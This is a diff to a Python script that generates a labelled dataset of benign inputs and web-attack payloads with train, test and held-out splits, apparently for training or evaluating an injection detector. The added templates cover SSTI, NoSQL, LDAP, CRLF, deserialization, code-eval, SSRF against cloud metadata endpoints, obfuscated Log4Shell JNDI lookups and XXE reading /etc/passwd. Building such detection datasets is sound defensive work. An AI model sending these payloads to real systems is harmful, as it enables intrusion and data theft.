@@ -141,9 +141,65 @@ ATTACKS: dict[str, dict[str, tuple[str, ...]]] = {
         "newline": ("\ncat /etc/passwd", "a\nid", "x\nwhoami\n"),
         "backtick": ("`cat /etc/passwd`", "`whoami`", "x`id`y"),  # held out
     },
+    "ssti": {
+        "jinja": (
+            "{{{n}*{n}}}", "{{config.items()}}", "{{''.__class__.__mro__[1].__subclasses__()}}",
+            "{{request.application.__globals__}}",
+        ),
+        "other": ("${{n}*{n}}", "<%= {n}*{n} %>", "#{{n}+{n}}", "*{T(java.lang.Runtime).getRuntime()}"),  # held out
+    },
+    "nosql": {
+        "operator": ('{"$ne": null}', '{"$gt": ""}', "email[$ne]=x", '{"$regex": ".*"}'),
+        "where": ('{"$where": "sleep({n})"}', '{"$or": [{}, {"a": "a"}]}', "user[$nin][]=x"),  # held out
+    },
+    "ldap": {
+        "filter": ("*)(uid=*))(|(uid=*", "admin)(&)", "*)(|(objectClass=*)", ")(cn=*))(|(cn=*"),
+        "blind": ("*)(|(password={c}*", "admin*)((|userPassword=*)"),  # held out
+    },
+    "crlf": {
+        "header": ("%0d%0aSet-Cookie: id={n}", "x\r\nX-Injected: {n}", "%0d%0aLocation: http://{h}/"),
+        "split": ("%0d%0a%0d%0a<b>{n}</b>", "\r\nHTTP/1.1 200 OK\r\n"),  # held out
+    },
+    "deserialization": {
+        "php": ('O:8:"stdClass":0:{}', 'O:{n}:"User":1:{s:4:"name";s:5:"admin";}', 'a:1:{i:0;O:8:"stdClass":0:{}}'),
+        "java": ("rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcA==", "aced0005737200", "!!python/object/apply:os.system ['id']"),  # held out
+    },
+    "code": {
+        "eval": ("eval(base64_decode('{c}'))", "__import__('os').popen('id').read()", "system('id')", "passthru($_GET['{c}'])"),
+        "other": (  # held out
+            "<?php system($_GET['x']); ?>", "require('child_process').exec('id')",
+            "Runtime.getRuntime().exec('id')", "os.system('whoami')",
+        ),
+    },
+    "ssrf": {
+        "internal": (
+            "http://127.0.0.1:{n}/admin", "http://localhost/server-status", "http://169.254.169.254/latest/meta-data/",
+            "http://[::1]:{n}/", "http://192.168.0.{n}/",
+        ),
+        "scheme": (  # held out
+            "gopher://127.0.0.1:{n}/_x", "dict://localhost:{n}/info", "ldap://127.0.0.1/",
+            "http://metadata.google.internal/computeMetadata/v1/",
+        ),
+    },
+    "log4shell": {
+        "jndi": ("${jndi:ldap://{h}/a}", "${jndi:rmi://{h}/x}", "${jndi:dns://{h}}"),
+        "obfuscated": ("${${lower:j}ndi:ldap://{h}/a}", "${${::-j}${::-n}di:ldap://{h}/a}", "${j${::-n}di:ldap://{h}/a}"),  # held out
+    },
+    "xxe": {
+        "entity": (
+            '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>',
+            '<!ENTITY % x SYSTEM "http://{h}/e.dtd">',
+        ),
+        "blind": ('<!DOCTYPE r [<!ENTITY % d SYSTEM "http://{h}/x"> %d;]>',),  # held out
+    },
 }
 HOLDOUT_TEMPLATES = frozenset(
-    {("sqli", "timeblind"), ("xss", "svg"), ("traversal", "absolute"), ("cmdi", "backtick")}
+    {
+        ("sqli", "timeblind"), ("xss", "svg"), ("traversal", "absolute"), ("cmdi", "backtick"),
+        ("ssti", "other"), ("nosql", "where"), ("ldap", "blind"), ("crlf", "split"),
+        ("deserialization", "java"), ("code", "other"), ("ssrf", "scheme"),
+        ("log4shell", "obfuscated"), ("xxe", "blind"),
+    }
 )
 
 
@@ -367,13 +423,13 @@ def make_benign(rng: random.Random, fakes: list[Faker], split: str) -> Sample:
 # --- assembling the dataset ---------------------------------------------------
 
 def generate(seed: int = 42, scale: float = 1.0) -> list[Sample]:
-    """Build all splits. ``scale`` shrinks or grows every split (1.0 = about 15k rows)."""
+    """Build all splits. ``scale`` shrinks or grows every split (1.0 = about 19k rows)."""
     train_templates = [(f, t) for f, ts in ATTACKS.items() for t in ts if (f, t) not in HOLDOUT_TEMPLATES]
     holdout_templates = sorted(HOLDOUT_TEMPLATES)
     plan = (  # split, benign count, attack count, templates, seed offset
-        ("train", 6000, 3000, train_templates, 0),
-        ("test", 1500, 750, train_templates, 1),
-        ("holdout", 1500, 750, holdout_templates, 2),
+        ("train", 8000, 5000, train_templates, 0),
+        ("test", 2000, 1200, train_templates, 1),
+        ("holdout", 2000, 1200, holdout_templates, 2),
     )
     samples: list[Sample] = []
     for split, n_benign, n_attack, templates, offset in plan:
